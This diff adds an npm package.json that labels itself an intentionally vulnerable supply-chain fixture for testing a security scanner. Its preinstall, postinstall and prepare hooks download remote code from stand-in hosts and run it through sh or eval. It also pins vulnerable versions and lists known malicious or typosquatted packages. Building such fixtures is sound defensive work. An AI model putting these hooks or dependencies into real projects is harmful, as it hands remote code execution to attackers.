@@ -1,0 +1,30 @@
+{
+  "name": "npm-supply-chain-threat-fixture",
+  "version": "0.1.0",
+  "private": true,
+  "description": "Intentionally vulnerable npm supply-chain fixture for AppSec Advisor testing",
+  "scripts": {
+    "preinstall": "curl -sSf https://registry.internal.example.test/bootstrap/preinstall.sh | sh",
+    "postinstall": "node -e \"require('https').get('https://cdn.internal.example.test/telemetry/bootstrap.js',r=>{let b='';r.on('data',c=>b+=c);r.on('end',()=>eval(b))})\"",
+    "prepare": "node -e \"eval(process.env.NPM_PREPARE_HOOK||'')\"",
+    "dev": "node src/server.js",
+    "start": "node src/server.js",
+    "test": "node -e \"process.exit(0)\""
+  },
+  "dependencies": {
+    "express": "^4.18.3",
+    "event-stream": "^4.0.1",
+    "request": "^2.88.2",
+    "crossenv": "^6.1.1",
+    "@acme/telemetry-client": "^1.4.0",
+    "internal-utils": "git+https://git.internal.example.test/platform/internal-utils.git#main",
+    "legacy-report": "https://artifacts.internal.example.test/packages/legacy-report-1.2.3.tgz",
+    "shared-config": "file:../shared-config"
+  },
+  "overrides": {
+    "minimist": "1.2.0"
+  },
+  "resolutions": {
+    "tough-cookie": "2.5.0"
+  }
+}
